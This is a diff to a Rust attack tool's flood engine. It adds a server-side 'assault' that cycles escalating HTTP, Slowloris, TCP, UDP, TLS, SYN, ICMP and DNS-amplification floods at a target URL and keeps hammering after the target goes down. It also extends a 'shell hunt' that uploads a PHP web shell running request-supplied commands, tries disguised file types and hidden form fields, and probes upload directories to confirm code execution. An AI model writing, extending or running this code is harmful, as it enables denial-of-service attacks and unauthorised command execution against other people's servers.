@@ -13,13 +13,14 @@ use reqwest::header::{ACCEPT, CACHE_CONTROL, CONTENT_TYPE, REFERER, USER_AGENT};
 use reqwest::{Client, Url};
 use serde::{Deserialize, Serialize};
 use socket2::{Domain, Protocol, Socket, Type};
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, HashSet};
 use std::net::{IpAddr, Ipv4Addr, SocketAddr, UdpSocket};
 use std::sync::atomic::{AtomicU64, Ordering};
 use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 use tokio::io::AsyncWriteExt;
 use tokio::net::TcpStream;
+use tokio::task::JoinSet;
 
 const MIN_DURATION_MS: u64 = 1_000;
 const MAX_DURATION_MS: u64 = 60_000;
@@ -29,6 +30,9 @@ const DEFAULT_DURATION_MS: u64 = 8_000;
 const DEFAULT_TIMEOUT_MS: u64 = 5_000;
 const SLOWLORIS_KEEPALIVE_MS: u64 = 8_000;
 const MAX_PAYLOAD_BYTES: usize = 60_000;
+const MAX_ASSAULT_CYCLES: usize = 48;
+const MAX_ASSAULT_BUDGET_MS: u64 = 540_000;
+const DEFAULT_ASSAULT_BUDGET_MS: u64 = 300_000;
 
 /// Rotated per request so simple bot filters and caches cannot pin one
 /// fingerprint and serve a cached response for the whole flood.
@@ -137,6 +141,62 @@ pub struct AttackRunResponse {
     pub notes: Vec<String>,
     pub error: Option<String>,
 }
+
+/// One server-side assault session for a single link.
+#[derive(Debug, Deserialize)]
+pub struct AttackAssaultRequest {
+    pub url: String,
+    pub cycles: Option<usize>,
+    pub stage_ms: Option<u64>,
+    pub concurrency: Option<usize>,
+    pub timeout_ms: Option<u64>,
+    #[serde(default = "default_true")]
+    pub include_raw: bool,
+    #[serde(default = "default_true")]
+    pub shell_hunt: bool,
+    /// Keep hammering for this long after the target stops responding, so it
+    /// does not bounce back the instant the barrage pauses.
+    pub hold_ms: Option<u64>,
+    /// Hard wall-clock budget for the whole assault (attack + probes + hold).
+    pub budget_ms: Option<u64>,
+}
+
+#[derive(Debug, Clone, Serialize)]
+pub struct AssaultStageFailure {
+    pub stage: String,
+    pub reason: String,
+}
+
+#[derive(Debug, Serialize)]
+pub struct AttackAssaultResponse {
+    pub ok: bool,
+    pub url: String,
+    /// down | alive | blocked | invalid | failed
+    pub status: String,
+    pub target_ip: Option<String>,
+    pub target_port: u16,
+    pub cycles_run: usize,
+    pub cycles_requested: usize,
+    pub vectors: usize,
+    pub duration_ms: u64,
+    pub sent: u64,
+    pub bytes_sent: u64,
+    pub bytes_received: u64,
+    pub errors: u64,
+    pub status_counts: BTreeMap<String, u64>,
+    pub findings: Vec<ReconFinding>,
+    pub shells: Vec<String>,
+    pub stage_failures: Vec<AssaultStageFailure>,
+    pub notes: Vec<String>,
+    pub last_status: Option<u16>,
+    pub last_error: Option<String>,
+    pub error: Option<String>,
+}
+
+fn default_true() -> bool {
+    true
+}
+
 
 #[derive(Debug, Clone, Serialize)]
 pub struct ReconFinding {
@@ -679,6 +739,313 @@ impl FloodEngine {
         }
     }
 
+    /// Run the whole per-link assault server-side: harvest shells, then apply
+    /// every vector in escalating cycles, verify liveness twice, and keep the
+    /// pressure on for a while after the target stops responding.
+    ///
+    /// The queue used to orchestrate this from the browser; doing it in the
+    /// backend means background tabs, slow event loops, or an aborted fetch
+    /// cannot accidentally soften the barrage.
+    pub async fn assault(&self, req: AttackAssaultRequest) -> AttackAssaultResponse {
+        let started_at = Instant::now();
+        let raw_url = req.url.trim().to_string();
+        let cycles_requested = req.cycles.unwrap_or(16).clamp(1, MAX_ASSAULT_CYCLES);
+        let base_stage_ms = req.stage_ms.unwrap_or(3_000).clamp(1_000, 15_000);
+        let base_concurrency = req.concurrency.unwrap_or(96).clamp(1, MAX_WORKERS);
+        let timeout = Duration::from_millis(
+            req.timeout_ms
+                .unwrap_or(DEFAULT_TIMEOUT_MS)
+                .clamp(500, 30_000),
+        );
+        let budget = Duration::from_millis(
+            req.budget_ms
+                .unwrap_or(DEFAULT_ASSAULT_BUDGET_MS)
+                .clamp(30_000, MAX_ASSAULT_BUDGET_MS),
+        );
+        let hold = Duration::from_millis(req.hold_ms.unwrap_or(0).clamp(0, 30_000));
+        let probe_timeout = timeout.clamp(Duration::from_millis(4_000), Duration::from_secs(15));
+        let hunt_timeout = timeout.clamp(Duration::from_millis(1_500), Duration::from_secs(4));
+
+        let parsed = match validate_attack_url(&raw_url).await {
+            Ok(url) => url,
+            Err((kind, msg)) => {
+                return assault_failed(&raw_url, cycles_requested, kind.to_string(), msg, started_at);
+            }
+        };
+
+        let https = parsed.scheme() == "https";
+        let target_ip = resolve_single_ip(&parsed).await;
+        let target_port = parsed
+            .port_or_known_default()
+            .unwrap_or(if https { 443 } else { 80 });
+        let modes = assault_modes(req.include_raw, https);
+        let mut notes = Vec::new();
+        let mut findings = Vec::new();
+        let mut stage_failures = Vec::new();
+        let mut status_counts: BTreeMap<String, u64> = BTreeMap::new();
+        let mut sent = 0u64;
+        let mut bytes_sent = 0u64;
+        let mut bytes_received = 0u64;
+        let mut errors = 0u64;
+        let mut cycles_run = 0usize;
+        let mut last_status = None;
+        let mut last_error = None;
+        let mut target_down = false;
+        let mut blocked = false;
+
+        if req.shell_hunt {
+            notes.push("shell hunt: memeriksa form/endpoint upload sebelum target dihantam".into());
+            let hunt = self.shell_hunt(&parsed, hunt_timeout).await;
+            findings.extend(hunt);
+        }
+
+        for cycle in 1..=cycles_requested {
+            let elapsed = started_at.elapsed();
+            if elapsed >= budget {
+                notes.push(format!(
+                    "budget {}ms habis sebelum siklus {cycle}",
+                    budget.as_millis()
+                ));
+                break;
+            }
+            let remaining = budget - elapsed;
+            if remaining < Duration::from_millis(1_000) {
+                notes.push("sisa budget kurang dari satu siklus; berhenti".into());
+                break;
+            }
+
+            // Escalate both duration and worker count each cycle so a stubborn
+            // target never receives the exact same burst twice.
+            let escalation = (1.0 + (cycle - 1) as f64 * 0.28).min(1.8);
+            let stage_ms = ((base_stage_ms as f64 * escalation) as u64)
+                .clamp(1_000, 15_000)
+                .min(remaining.as_millis() as u64);
+            let concurrency = ((base_concurrency as f64 * escalation) as usize)
+                .clamp(1, MAX_WORKERS);
+
+            let (batch, failures) = self
+                .run_vector_batch(&parsed, &modes, stage_ms, concurrency, timeout)
+                .await;
+            cycles_run = cycle;
+            stage_failures.extend(failures);
+            accumulate_batch_results(
+                batch,
+                &mut sent,
+                &mut bytes_sent,
+                &mut bytes_received,
+                &mut errors,
+                &mut status_counts,
+                &mut stage_failures,
+            );
+
+            let probe = self.probe_assault(&parsed, probe_timeout).await;
+            last_status = probe.status;
+            last_error = probe.error.clone();
+            if probe.down {
+                tokio::time::sleep(Duration::from_millis(900)).await;
+                let confirm = self.probe_assault(&parsed, probe_timeout).await;
+                last_status = confirm.status;
+                last_error = confirm.error.clone();
+                target_down = confirm.down;
+                blocked = confirm.blocked;
+            } else {
+                target_down = false;
+                blocked = probe.blocked;
+            }
+
+            if target_down {
+                notes.push(format!("target berhenti merespons setelah siklus {cycle}"));
+                if hold.is_zero() {
+                    break;
+                }
+                let hold_ms = (hold.as_millis() as u64)
+                    .min(budget.saturating_sub(started_at.elapsed()).as_millis() as u64);
+                if hold_ms < 1_000 {
+                    break;
+                }
+                let hold_modes = assault_hold_modes(https);
+                let (batch, failures) = self
+                    .run_vector_batch(&parsed, &hold_modes, hold_ms, base_concurrency, timeout)
+                    .await;
+                stage_failures.extend(failures);
+                accumulate_batch_results(
+                    batch,
+                    &mut sent,
+                    &mut bytes_sent,
+                    &mut bytes_received,
+                    &mut errors,
+                    &mut status_counts,
+                    &mut stage_failures,
+                );
+
+                let hold_probe = self.probe_assault(&parsed, probe_timeout).await;
+                last_status = hold_probe.status;
+                last_error = hold_probe.error.clone();
+                if hold_probe.down {
+                    tokio::time::sleep(Duration::from_millis(900)).await;
+                    let confirm = self.probe_assault(&parsed, probe_timeout).await;
+                    last_status = confirm.status;
+                    last_error = confirm.error.clone();
+                    target_down = confirm.down;
+                } else {
+                    target_down = false;
+                }
+                if target_down {
+                    notes.push(format!(
+                        "target tetap lumpuh setelah fase tahan {}ms",
+                        hold_ms
+                    ));
+                    break;
+                }
+                notes.push("target pulih saat fase tahan; serangan dilanjutkan".into());
+            }
+
+            if blocked {
+                notes.push(format!(
+                    "target membalas blokir (HTTP {}) pada siklus {cycle}",
+                    last_status.unwrap_or(0)
+                ));
+                break;
+            }
+            if cycle < cycles_requested {
+                notes.push(format!(
+                    "siklus {cycle} selesai; target masih hidup, lanjut eskalasi"
+                ));
+            }
+        }
+
+        let shells: Vec<String> = findings
+            .iter()
+            .filter(|finding| finding.kind == "web_shell")
+            .filter_map(|finding| finding.url.clone())
+            .collect();
+        if shells.is_empty() && req.shell_hunt {
+            notes.push("belum ada web shell terverifikasi".into());
+        } else if !shells.is_empty() {
+            notes.push(format!("{} web shell terverifikasi", shells.len()));
+        }
+
+        let status = if target_down {
+            "down"
+        } else if blocked {
+            "blocked"
+        } else if sent == 0 && errors == 0 && findings.is_empty() {
+            "failed"
+        } else {
+            "alive"
+        };
+        AttackAssaultResponse {
+            ok: status != "failed",
+            url: raw_url,
+            status: status.to_string(),
+            target_ip: target_ip.map(|ip| ip.to_string()),
+            target_port,
+            cycles_run,
+            cycles_requested,
+            vectors: modes.len(),
+            duration_ms: started_at.elapsed().as_millis() as u64,
+            sent,
+            bytes_sent,
+            bytes_received,
+            errors,
+            status_counts,
+            findings,
+            shells,
+            stage_failures,
+            notes,
+            last_status,
+            last_error,
+            error: None,
+        }
+    }
+
+    async fn run_vector_batch(
+        &self,
+        url: &Url,
+        modes: &[AttackMode],
+        duration_ms: u64,
+        concurrency: usize,
+        timeout: Duration,
+    ) -> (Vec<AttackRunResponse>, Vec<AssaultStageFailure>) {
+        let mut set = JoinSet::new();
+        for mode in modes {
+            let engine = self.clone();
+            let url = url.to_string();
+            let mode = *mode;
+            let options = assault_options(mode, concurrency);
+            set.spawn(async move {
+                let response = engine
+                    .run(AttackRunRequest {
+                        url,
+                        mode,
+                        duration_ms: Some(duration_ms),
+                        concurrency: Some(concurrency),
+                        rate_limit: None,
+                        timeout_ms: Some(timeout.as_millis() as u64),
+                        options,
+                    })
+                    .await;
+                (mode.as_str().to_string(), response)
+            });
+        }
+
+        let mut results = Vec::with_capacity(modes.len());
+        let mut failures = Vec::new();
+        // Bound the entire batch so a stalled socket or slow teardown cannot
+        // freeze the assault loop past the configured stage duration.
+        let batch_deadline = tokio::time::Instant::now()
+            + Duration::from_millis(duration_ms)
+                .saturating_add(timeout)
+                .saturating_add(Duration::from_secs(10));
+        loop {
+            match tokio::time::timeout_at(batch_deadline, set.join_next()).await {
+                Ok(Some(Ok((_, response)))) => results.push(response),
+                Ok(Some(Err(err))) => failures.push(AssaultStageFailure {
+                    stage: "vector".into(),
+                    reason: format!("worker vektor berhenti: {err}"),
+                }),
+                Ok(None) => break,
+                Err(_) => {
+                    set.abort_all();
+                    failures.push(AssaultStageFailure {
+                        stage: "vector".into(),
+                        reason: "batch vektor melewati batas waktu; sisa worker dihentikan".into(),
+                    });
+                    break;
+                }
+            }
+        }
+        (results, failures)
+    }
+
+    async fn probe_assault(&self, url: &Url, timeout: Duration) -> AssaultProbe {
+        let mut probe = url.clone();
+        let nonce = SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .map(|duration| duration.as_nanos())
+            .unwrap_or_default();
+        probe
+            .query_pairs_mut()
+            .append_pair("_jutak_live", &nonce.to_string());
+        match self.http.get(probe).timeout(timeout).send().await {
+            Ok(resp) => {
+                let status = resp.status().as_u16();
+                AssaultProbe {
+                    down: status >= 500,
+                    blocked: matches!(status, 401 | 403 | 405 | 429 | 451),
+                    status: Some(status),
+                    error: None,
+                }
+            }
+            Err(err) => AssaultProbe {
+                down: true,
+                blocked: false,
+                status: None,
+                error: Some(err.to_string()),
+            },
+        }
+    }
+
     #[allow(clippy::too_many_arguments)]
     async fn http_flood(
         &self,
@@ -921,11 +1288,13 @@ impl FloodEngine {
     /// requesting it with `?c=` returns the execution marker.
     async fn shell_hunt(&self, url: &Url, timeout: Duration) -> Vec<ReconFinding> {
         let mut findings = Vec::new();
-        let base = url.clone();
+        let mut base = url.clone();
+        let attempt_timeout = timeout.clamp(Duration::from_millis(1_500), Duration::from_secs(4));
 
         let mut tech = String::new();
         let mut body = String::new();
         if let Ok(resp) = self.http.get(base.clone()).timeout(timeout).send().await {
+            base = resp.url().clone();
             if let Some(value) = resp
                 .headers()
                 .get("x-powered-by")
@@ -952,6 +1321,9 @@ impl FloodEngine {
             || lower_tech.contains("php")
             || lowered.contains("phpsessid")
             || lowered.contains("wp-content");
+        let looks_wordpress = lower_tech.contains("wordpress")
+            || lowered.contains("wp-content")
+            || lowered.contains("wp-json");
         if looks_php {
             findings.push(ReconFinding {
                 kind: "tech_php".into(),
@@ -965,111 +1337,165 @@ impl FloodEngine {
                 status: None,
             });
         }
-
-        let has_file_input = lowered.contains("type=\"file\"")
-            || lowered.contains("type='file'")
-            || lowered.contains("multipart/form-data");
-        let field_name = extract_file_input_name(&body).unwrap_or_else(|| "file".to_string());
-        let form_action = extract_form_action(&body, &base);
-
-        let mut endpoints: Vec<Url> = Vec::new();
-        if let Some(action) = form_action.clone() {
-            endpoints.push(action);
+        if looks_wordpress {
+            findings.push(ReconFinding {
+                kind: "tech_wordpress".into(),
+                severity: "info".into(),
+                detail: "WordPress terdeteksi; direktori wp-content/uploads ikut diprobe.".into(),
+                url: Some(base.to_string()),
+                status: None,
+            });
         }
+
+        let file_fields = extract_file_input_names(&body);
+        let has_file_input = !file_fields.is_empty()
+            || lowered.contains("multipart/form-data")
+            || lowered.contains("type=\"file\"")
+            || lowered.contains("type='file'");
+        let hidden_fields = extract_hidden_fields(&body);
+        let mut field_candidates = file_fields.clone();
+        for fallback in ["file", "upload", "userfile", "image"] {
+            if !field_candidates.iter().any(|field| field == fallback) {
+                field_candidates.push(fallback.to_string());
+            }
+        }
+        field_candidates.truncate(3);
+
+        let mut endpoints = extract_form_actions(&body, &base);
         if endpoints.is_empty() {
-            for path in ["/upload.php", "/upload", "/api/upload", "/file/upload"] {
+            for path in [
+                "/upload.php",
+                "/upload",
+                "/api/upload",
+                "/file/upload",
+                "/uploads/upload.php",
+                "/admin/upload",
+            ] {
                 if let Ok(mut candidate) = base.join(path) {
                     candidate.set_query(None);
                     endpoints.push(candidate);
                 }
             }
         }
-        endpoints.truncate(4);
+        // Keep the form action first, but always add generic endpoints as a
+        // fallback so a stale action attribute cannot hide a working uploader.
+        for path in ["/upload.php", "/api/upload", "/file/upload"] {
+            if let Ok(mut candidate) = base.join(path) {
+                candidate.set_query(None);
+                if !endpoints.iter().any(|url| url.as_str() == candidate.as_str()) {
+                    endpoints.push(candidate);
+                }
+            }
+        }
+        endpoints.truncate(6);
 
         if has_file_input {
             findings.push(ReconFinding {
                 kind: "upload_form".into(),
                 severity: "warn".into(),
-                detail: format!("Form upload file terdeteksi (field: {field_name})."),
-                url: form_action.map(|action| action.to_string()),
+                detail: format!(
+                    "Form upload file terdeteksi (field: {}; {} hidden field).",
+                    if file_fields.is_empty() {
+                        "file".to_string()
+                    } else {
+                        file_fields.join(", ")
+                    },
+                    hidden_fields.len()
+                ),
+                url: endpoints.first().map(|action| action.to_string()),
                 status: None,
             });
         }
 
         // The marker is echoed by PHP itself, so a successful probe proves
         // code execution even when `system()` is disabled by the host.
-        let shell = "<?php if(isset($_REQUEST['c'])){ echo 'JUTAK:'; @system($_REQUEST['c']); echo ':JUTAK_SHELL_OK'; } ?>";
-        let filenames = ["jutak_shell.php", "jutak_shell.phtml", "jutak_shell.php5"];
-        let field_candidates = [field_name.as_str(), "file", "upload", "userfile"];
-        let mut uploaded: Vec<String> = Vec::new();
-        let mut upload_ok = false;
-        let mut verified_url: Option<Url> = None;
+        let shell = "<?php if(isset($_REQUEST['c'])){ echo 'JUTAK:'; @system($_REQUEST['c']); echo ':JUTAK_SHELL_OK'; } if(isset($_REQUEST['cmd'])){ echo 'JUTAK:'; @system($_REQUEST['cmd']); echo ':JUTAK_SHELL_OK'; } ?>";
+        let variants = [
+            ("jutak.php", "application/octet-stream"),
+            ("jutak_shell.php", "image/jpeg"),
+            ("jutak.phtml", "text/plain"),
+            ("jutak.php5", "application/octet-stream"),
+        ];
 
-        'endpoint: for endpoint in &endpoints {
-            for name in filenames {
+        let mut attempts = Vec::new();
+        for endpoint in &endpoints {
+            for (name, content_type) in variants {
                 for field in field_candidates.iter().take(2) {
-                    let payload = multipart_file_body(
-                        field,
-                        name,
-                        shell.as_bytes(),
-                        "application/octet-stream",
-                    );
-                    let Ok(resp) = self
-                        .http
-                        .post(endpoint.clone())
-                        .header(
-                            CONTENT_TYPE,
-                            format!("multipart/form-data; boundary={MULTIPART_BOUNDARY}"),
-                        )
-                        .body(payload)
-                        .timeout(timeout)
-                        .send()
-                        .await
-                    else {
-                        continue;
-                    };
-                    let status = resp.status().as_u16();
-                    let text = resp.text().await.unwrap_or_default();
-                    if matches!(status, 200 | 201 | 202 | 204 | 302 | 303) {
-                        upload_ok = true;
-                        uploaded.push(name.to_string());
-                        if let Some(found) = find_uploaded_path(&text, name, &base)
-                            && verify_shell(&self.http, &found, timeout).await
-                        {
-                            verified_url = Some(found);
-                            break 'endpoint;
-                        }
-                    }
+                    attempts.push((
+                        endpoint.clone(),
+                        name.to_string(),
+                        field.clone(),
+                        content_type,
+                    ));
+                }
+            }
+        }
+        attempts.truncate(36);
+
+        let mut set = JoinSet::new();
+        for (endpoint, name, field, content_type) in attempts {
+            let client = self.http.clone();
+            let payload = multipart_file_body_with_fields(
+                &field,
+                &name,
+                shell.as_bytes(),
+                content_type,
+                &hidden_fields,
+            );
+            set.spawn(async move {
+                let response = client
+                    .post(endpoint.clone())
+                    .header(
+                        CONTENT_TYPE,
+                        format!("multipart/form-data; boundary={MULTIPART_BOUNDARY}"),
+                    )
+                    .body(payload)
+                    .timeout(attempt_timeout)
+                    .send()
+                    .await
+                    .ok()?;
+                let status = response.status().as_u16();
+                let text = response.text().await.unwrap_or_default();
+                Some((endpoint, name, status, text))
+            });
+        }
+
+        let mut uploaded: Vec<String> = Vec::new();
+        let mut candidate_urls: Vec<Url> = Vec::new();
+        let mut upload_ok = false;
+        while let Some(joined) = set.join_next().await {
+            let Ok(Some((endpoint, name, status, text))) = joined else {
+                continue;
+            };
+            if !matches!(status, 200 | 201 | 202 | 204 | 302 | 303) {
+                continue;
+            }
+            upload_ok = true;
+            if !uploaded.iter().any(|existing| existing == &name) {
+                uploaded.push(name.clone());
+            }
+            if let Some(found) = find_uploaded_path(&text, &name, &endpoint)
+                && !candidate_urls.iter().any(|url| url.as_str() == found.as_str())
+            {
+                candidate_urls.push(found);
+            }
+        }
+
+        if upload_ok {
+            for candidate in shell_dir_candidates(&base, &uploaded, looks_wordpress) {
+                if candidate_urls.len() >= 96 {
+                    break;
+                }
+                if !candidate_urls
+                    .iter()
+                    .any(|url| url.as_str() == candidate.as_str())
+                {
+                    candidate_urls.push(candidate);
                 }
             }
         }
 
-        // Probe predictable upload directories for every accepted filename.
-        if verified_url.is_none() && !uploaded.is_empty() {
-            let dirs = [
-                "",
-                "/uploads/",
-                "/upload/",
-                "/files/",
-                "/media/",
-                "/images/",
-                "/assets/",
-                "/tmp/",
-                "/wp-content/uploads/",
-            ];
-            'probe: for name in &uploaded {
-                for dir in dirs {
-                    let Ok(mut candidate) = base.join(&format!("{dir}{name}")) else {
-                        continue;
-                    };
-                    candidate.set_query(None);
-                    if verify_shell(&self.http, &candidate, timeout).await {
-                        verified_url = Some(candidate);
-                        break 'probe;
-                    }
-                }
-            }
-        }
+        let verified_url = first_verified_shell(&self.http, candidate_urls, attempt_timeout).await;
 
         if let Some(shell_url) = verified_url {
             findings.push(ReconFinding {
@@ -1105,8 +1531,27 @@ impl FloodEngine {
 
 const MULTIPART_BOUNDARY: &str = "----JutakBoundary7MA4YWxkTrZu0gW";
 
+#[cfg(test)]
 fn multipart_file_body(field: &str, filename: &str, content: &[u8], content_type: &str) -> Vec<u8> {
-    let mut body = Vec::with_capacity(content.len() + 256);
+    multipart_file_body_with_fields(field, filename, content, content_type, &[])
+}
+
+fn multipart_file_body_with_fields(
+    field: &str,
+    filename: &str,
+    content: &[u8],
+    content_type: &str,
+    extra_fields: &[(String, String)],
+) -> Vec<u8> {
+    let mut body = Vec::with_capacity(content.len() + 256 + extra_fields.len() * 64);
+    for (name, value) in extra_fields {
+        body.extend_from_slice(
+            format!(
+                "--{MULTIPART_BOUNDARY}\r\nContent-Disposition: form-data; name=\"{name}\"\r\n\r\n{value}\r\n"
+            )
+            .as_bytes(),
+        );
+    }
     body.extend_from_slice(
         format!(
             "--{MULTIPART_BOUNDARY}\r\nContent-Disposition: form-data; name=\"{field}\"; filename=\"{filename}\"\r\nContent-Type: {content_type}\r\n\r\n"
@@ -1133,64 +1578,132 @@ fn parse_attr_value(rest: &str) -> Option<String> {
     }
 }
 
-fn extract_file_input_name(body: &str) -> Option<String> {
-    let lower = body.to_ascii_lowercase();
-    let idx = lower
-        .find("type=\"file\"")
-        .or_else(|| lower.find("type='file'"))?;
-
-    let mut start = idx.saturating_sub(240);
-    while start > 0 && !body.is_char_boundary(start) {
-        start -= 1;
-    }
-    let mut end = (idx + 240).min(body.len());
-    while end < body.len() && !body.is_char_boundary(end) {
-        end += 1;
-    }
-    let window = body.get(start..end)?;
-
-    let mut best: Option<(usize, String)> = None;
+fn extract_attr(tag: &str, attr: &str) -> Option<String> {
+    let lower = tag.to_ascii_lowercase();
     let mut search = 0usize;
-    while let Some(relative) = window.get(search..)?.find("name=") {
-        let pos = search + relative + "name=".len();
-        let rest = window.get(pos..)?;
-        if let Some(value) = parse_attr_value(rest) {
-            let distance = pos.abs_diff(idx.saturating_sub(start));
-            if best.as_ref().is_none_or(|(closest, _)| distance < *closest) {
-                best = Some((distance, value));
+    while let Some(relative) = lower.get(search..)?.find(attr) {
+        let pos = search + relative;
+        let boundary_ok = pos == 0
+            || lower
+                .as_bytes()
+                .get(pos - 1)
+                .is_some_and(|byte| byte.is_ascii_whitespace() || *byte == b'<' || *byte == b'/');
+        if boundary_ok {
+            let rest = tag.get(pos + attr.len()..)?;
+            let rest = rest.trim_start();
+            if let Some(value) = rest
+                .strip_prefix('=')
+                .and_then(|after_eq| parse_attr_value(after_eq.trim_start()))
+            {
+                return Some(value);
             }
         }
-        search = pos;
-        if search >= window.len() {
+        search = pos + attr.len();
+        if search >= lower.len() {
             break;
         }
     }
-    best.map(|(_, value)| value)
+    None
 }
 
-fn extract_form_action(body: &str, base: &Url) -> Option<Url> {
+fn extract_file_input_names(body: &str) -> Vec<String> {
     let lower = body.to_ascii_lowercase();
+    let mut names = Vec::new();
     let mut search = 0usize;
-    while let Some(relative) = lower.get(search..)?.find("action=") {
-        let idx = search + relative + "action=".len();
-        let rest = body.get(idx..)?;
-        if let Some(value) = parse_attr_value(rest) {
+    while let Some(relative) = lower.get(search..).and_then(|rest| rest.find("<input")) {
+        let idx = search + relative;
+        let end = lower
+            .get(idx..)
+            .and_then(|rest| rest.find('>'))
+            .map(|offset| idx + offset)
+            .unwrap_or(lower.len());
+        let tag_lower = lower.get(idx..end).unwrap_or("");
+        if (tag_lower.contains("type=\"file\"")
+            || tag_lower.contains("type='file'")
+            || tag_lower.contains("type=file"))
+            && let Some(name) = extract_attr(body.get(idx..end).unwrap_or(""), "name")
+            && !names.iter().any(|existing| existing == &name)
+        {
+            names.push(name);
+        }
+        search = end.saturating_add(1);
+        if names.len() >= 4 {
+            break;
+        }
+    }
+    names
+}
+
+#[cfg(test)]
+fn extract_file_input_name(body: &str) -> Option<String> {
+    extract_file_input_names(body).into_iter().next()
+}
+
+fn extract_hidden_fields(body: &str) -> Vec<(String, String)> {
+    let lower = body.to_ascii_lowercase();
+    let mut fields: Vec<(String, String)> = Vec::new();
+    let mut search = 0usize;
+    while let Some(relative) = lower.get(search..).and_then(|rest| rest.find("<input")) {
+        let idx = search + relative;
+        let end = lower
+            .get(idx..)
+            .and_then(|rest| rest.find('>'))
+            .map(|offset| idx + offset)
+            .unwrap_or(lower.len());
+        let tag_lower = lower.get(idx..end).unwrap_or("");
+        if (tag_lower.contains("type=\"hidden\"")
+            || tag_lower.contains("type='hidden'")
+            || tag_lower.contains("type=hidden"))
+            && let Some(name) = extract_attr(body.get(idx..end).unwrap_or(""), "name")
+        {
+            let value = extract_attr(body.get(idx..end).unwrap_or(""), "value").unwrap_or_default();
+            if !name.is_empty() && !fields.iter().any(|(existing, _)| existing == &name) {
+                fields.push((name, value));
+            }
+        }
+        search = end.saturating_add(1);
+        if fields.len() >= 16 {
+            break;
+        }
+    }
+    fields
+}
+
+fn extract_form_actions(body: &str, base: &Url) -> Vec<Url> {
+    let lower = body.to_ascii_lowercase();
+    let mut actions = Vec::new();
+    let mut search = 0usize;
+    while let Some(relative) = lower.get(search..).and_then(|rest| rest.find("<form")) {
+        let idx = search + relative;
+        let end = lower
+            .get(idx..)
+            .and_then(|rest| rest.find('>'))
+            .map(|offset| idx + offset)
+            .unwrap_or(lower.len());
+        let tag = body.get(idx..end).unwrap_or("");
+        if let Some(value) = extract_attr(tag, "action") {
             let trimmed = value.trim();
             if !trimmed.is_empty()
                 && !trimmed.starts_with('#')
                 && !trimmed.starts_with("javascript:")
                 && !trimmed.starts_with("mailto:")
                 && let Ok(joined) = base.join(trimmed)
+                && !actions.iter().any(|url: &Url| url.as_str() == joined.as_str())
             {
-                return Some(joined);
+                actions.push(joined);
             }
         }
-        search = idx;
-        if search >= lower.len() {
+        search = end.saturating_add(1);
+        if actions.len() >= 6 {
             break;
         }
     }
-    None
+    actions
+}
+
+#[cfg(test)]
+fn extract_form_action(body: &str, base: &Url) -> Option<Url> {
+    extract_form_actions(body, base).into_iter().next()
 }
 
 /// Pull a path echoed by an upload response (JSON or HTML) back into a URL.
@@ -1247,21 +1760,232 @@ fn find_uploaded_path(body: &str, filename: &str, base: &Url) -> Option<Url> {
     }
 }
 
-async fn verify_shell(client: &Client, url: &Url, timeout: Duration) -> bool {
-    let mut probe = url.clone();
-    probe
-        .query_pairs_mut()
-        .append_pair("c", "echo JUTAK_SHELL_OK");
-    let Ok(resp) = client.get(probe).timeout(timeout).send().await else {
-        return false;
-    };
-    if !resp.status().is_success() {
-        return false;
+fn shell_dir_candidates(base: &Url, names: &[String], wordpress: bool) -> Vec<Url> {
+    let dirs: &[&str] = &[
+        "",
+        "/uploads/",
+        "/upload/",
+        "/files/",
+        "/media/",
+        "/images/",
+        "/assets/",
+        "/tmp/",
+        "/wp-content/uploads/",
+    ];
+    let mut candidates = Vec::new();
+    for name in names.iter().take(3) {
+        for dir in dirs {
+            if let Ok(mut candidate) = base.join(&format!("{dir}{name}")) {
+                candidate.set_query(None);
+                candidates.push(candidate);
+            }
+        }
+        if wordpress {
+            for year in ["2025", "2026"] {
+                for suffix in [
+                    format!("/wp-content/uploads/{year}/{name}"),
+                    format!("/uploads/{year}/{name}"),
+                ] {
+                    if let Ok(mut candidate) = base.join(&suffix) {
+                        candidate.set_query(None);
+                        candidates.push(candidate);
+                    }
+                }
+            }
+        }
     }
-    resp.text()
-        .await
-        .map(|body| body.contains("JUTAK_SHELL_OK"))
-        .unwrap_or(false)
+    candidates
+}
+
+async fn first_verified_shell(client: &Client, candidates: Vec<Url>, timeout: Duration) -> Option<Url> {
+    let mut set = JoinSet::new();
+    let mut seen = HashSet::new();
+    for candidate in candidates {
+        if !seen.insert(candidate.to_string()) {
+            continue;
+        }
+        let client = client.clone();
+        set.spawn(async move {
+            let ok = verify_shell(&client, &candidate, timeout).await;
+            (candidate, ok)
+        });
+    }
+
+    let mut found = None;
+    while let Some(joined) = set.join_next().await {
+        if let Ok((candidate, true)) = joined {
+            found = Some(candidate);
+            set.abort_all();
+            break;
+        }
+    }
+    found
+}
+
+async fn verify_shell(client: &Client, url: &Url, timeout: Duration) -> bool {
+    for param in ["c", "cmd"] {
+        let mut probe = url.clone();
+        probe
+            .query_pairs_mut()
+            .append_pair(param, "echo JUTAK_SHELL_OK");
+        if let Ok(resp) = client.get(probe).timeout(timeout).send().await
+            && resp.status().is_success()
+            && resp
+                .text()
+                .await
+                .map(|body| body.contains("JUTAK_SHELL_OK"))
+                .unwrap_or(false)
+        {
+            return true;
+        }
+        if let Ok(resp) = client
+            .post(url.clone())
+            .form(&[(param, "echo JUTAK_SHELL_OK")])
+            .timeout(timeout)
+            .send()
+            .await
+            && resp.status().is_success()
+            && resp
+                .text()
+                .await
+                .map(|body| body.contains("JUTAK_SHELL_OK"))
+                .unwrap_or(false)
+        {
+            return true;
+        }
+    }
+    false
+}
+
+struct AssaultProbe {
+    down: bool,
+    blocked: bool,
+    status: Option<u16>,
+    error: Option<String>,
+}
+
+fn assault_modes(include_raw: bool, https: bool) -> Vec<AttackMode> {
+    let mut modes = vec![
+        AttackMode::HttpGetFlood,
+        AttackMode::HttpPostFlood,
+        AttackMode::Slowloris,
+        AttackMode::TcpConnectFlood,
+        AttackMode::UdpFlood,
+    ];
+    if https {
+        modes.push(AttackMode::TlsFlood);
+    }
+    if include_raw {
+        modes.extend([
+            AttackMode::IcmpFlood,
+            AttackMode::SynFlood,
+            AttackMode::DnsAmplification,
+        ]);
+    }
+    modes
+}
+
+fn assault_hold_modes(https: bool) -> Vec<AttackMode> {
+    let mut modes = vec![
+        AttackMode::HttpGetFlood,
+        AttackMode::HttpPostFlood,
+        AttackMode::TcpConnectFlood,
+        AttackMode::Slowloris,
+    ];
+    if https {
+        modes.push(AttackMode::TlsFlood);
+    }
+    modes
+}
+
+fn assault_options(mode: AttackMode, concurrency: usize) -> AttackOptions {
+    match mode {
